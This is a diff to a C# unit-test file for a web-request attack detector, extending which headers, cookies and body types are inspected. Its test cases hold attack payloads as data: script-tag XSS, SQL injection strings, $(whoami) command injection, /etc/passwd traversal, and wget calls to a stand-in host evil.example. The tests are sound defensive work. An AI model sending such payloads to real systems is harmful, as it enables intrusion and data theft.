@@ -86,10 +86,82 @@ public class AttackDetectorTests
         Assert.Equal((AttackCategory.BadUserAgent, RequestLocation.Header, "User-Agent"), (finding!.Category, finding.Location, finding.Name));
     }
 
-    [Fact]
-    public void Other_headers_are_not_inspected()
+    [Theory]
+    [InlineData("X-Custom", "<script>alert(1)</script>", AttackCategory.CrossSiteScripting)]
+    [InlineData("X-Api-Version", "' OR '1'='1", AttackCategory.SqlInjection)]
+    [InlineData("Content-Type", "text/plain; $(whoami)", AttackCategory.CommandInjection)]
+    [InlineData("Accept-Language", "../../etc/passwd", AttackCategory.PathTraversal)]
+    [InlineData("Referer", "https://x.example/; wget http://evil.example/x", AttackCategory.CommandInjection)]
+    [InlineData("Authorization", "Bearer x' or 1=1--", AttackCategory.SqlInjection)]
+    public void Every_header_is_inspected_for_every_category(string name, string value, AttackCategory expected)
     {
-        Assert.Null(Detector().Inspect(Request(headers: ("X-Custom", "<script>alert(1)</script>"))));
+        var finding = Detector().Inspect(Request(headers: (name, value)));
+
+        Assert.Equal((expected, RequestLocation.Header, name), (finding?.Category, finding?.Location, finding?.Name));
+    }
+
+    [Theory]
+    [InlineData("..%2F..%2Fetc%2Fpasswd", AttackCategory.PathTraversal)]
+    [InlineData("x%3B%20wget%20evil.example%2Fx", AttackCategory.CommandInjection)]
+    public void Cookies_are_inspected_for_every_category(string value, AttackCategory expected)
+    {
+        var finding = Detector().Inspect(Request(headers: ("Cookie", "session=abc; pref=" + value)));
+
+        Assert.Equal((expected, RequestLocation.Cookie, "pref"), (finding?.Category, finding?.Location, finding?.Name));
+    }
+
+    [Fact]
+    public void Header_names_are_inspected_too()
+    {
+        var finding = Detector().Inspect(Request(headers: ("X-'or'1'='1", "x")));
+
+        Assert.Equal((AttackCategory.SqlInjection, RequestLocation.Header), (finding?.Category, finding?.Location));
+    }
+
+    [Theory]
+    [InlineData("Host")]
+    [InlineData("Content-Length")]
+    [InlineData("Transfer-Encoding")]
+    [InlineData("Connection")]
+    [InlineData("X-Forwarded-For")]
+    [InlineData("x-forwarded-proto")]
+    [InlineData("X-Forwarded-Host")]
+    [InlineData("X-Forwarded-Prefix")]
+    [InlineData("Forwarded")]
+    [InlineData(":path")]
+    public void Headers_the_gateway_checks_or_overwrites_are_not_inspected(string name) =>
+        Assert.Null(Detector().Inspect(Request(headers: (name, "<script>alert(1)</script>"))));
+
+    [Fact]
+    public void Attack_tool_user_agents_are_only_checked_in_the_user_agent()
+    {
+        Assert.Equal(AttackCategory.BadUserAgent, Detector().Inspect(Request(headers: ("User-Agent", "sqlmap/1.7")))?.Category);
+        Assert.Null(Detector().Inspect(Request(headers: ("X-Tool", "sqlmap/1.7"))));
+    }
+
+    [Fact]
+    public void Header_values_are_inspected_up_to_the_limit()
+    {
+        var padding = new string('a', AttackDetector.MaxHeaderValueLength - 20);
+
+        Assert.NotNull(Detector().Inspect(Request(headers: ("X-Data", padding + " <script>"))));
+        Assert.Null(Detector().Inspect(Request(headers: ("X-Data", padding + new string('a', 30) + " <script>"))));
+    }
+
+    [Fact]
+    public void Ordinary_browser_headers_are_not_flagged()
+    {
+        var request = Request("/", "",
+            ("Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8"),
+            ("Accept-Language", "nl-BE,nl;q=0.9,en;q=0.8"),
+            ("Accept-Encoding", "gzip, deflate, br, zstd"),
+            ("Sec-CH-UA", "\"Google Chrome\";v=\"131\", \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\""),
+            ("Sec-Fetch-Site", "same-origin"),
+            ("If-None-Match", "W/\"5e15153d-120f\""),
+            ("Authorization", "Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.abc-def_ghi"),
+            ("Cookie", "_ga=GA1.1.123.456; CookieConsent={stamp:%27-1%27%2Cnecessary:true%2Cregion:%27be%27}"));
+
+        Assert.Null(Detector().Inspect(request));
     }
 
     [Fact]
@@ -128,7 +200,7 @@ public class AttackDetectorTests
     [Fact]
     public void Body_is_ignored_unless_enabled()
     {
-        Assert.Null(Detector().Inspect(Request(), Body("text/plain", "<script>alert(1)</script>")));
+        Assert.Null(Detector(s => s.InspectBody = false).Inspect(Request(), Body("text/plain", "<script>alert(1)</script>")));
     }
 
     [Fact]
@@ -169,9 +241,10 @@ public class AttackDetectorTests
     }
 
     [Fact]
-    public void Binary_bodies_are_not_inspected()
+    public void Text_with_a_binary_type_is_still_inspected()
     {
-        Assert.Null(Detector(s => s.InspectBody = true).Inspect(Request(), Body("image/png", "<script>alert(1)</script>")));
+        // Before step 62 the declared type decided; a backend may read the body whatever its type says.
+        Assert.NotNull(Detector(s => s.InspectBody = true).Inspect(Request(), Body("image/png", "<script>alert(1)</script>")));
     }
 
     [Fact]
@@ -179,7 +252,10 @@ public class AttackDetectorTests
     {
         Assert.Equal(AttackSignatures.All.Count, AttackSignatures.All.Select(s => s.Id).Distinct().Count());
         Assert.All(AttackSignatures.All, s => Assert.NotNull(new System.Text.RegularExpressions.Regex(s.Pattern, System.Text.RegularExpressions.RegexOptions.NonBacktracking)));
-        Assert.Equal(Enum.GetValues<AttackCategory>().Length, AttackSignatures.All.Select(s => s.Category).Distinct().Count());
+        // Every category has signatures, except header injection: a code check (it needs the line breaks).
+        Assert.Equal(
+            Enum.GetValues<AttackCategory>().Where(c => c != AttackCategory.HeaderInjection).Order(),
+            AttackSignatures.All.Select(s => s.Category).Distinct().Order());
     }
 
     /// <summary>
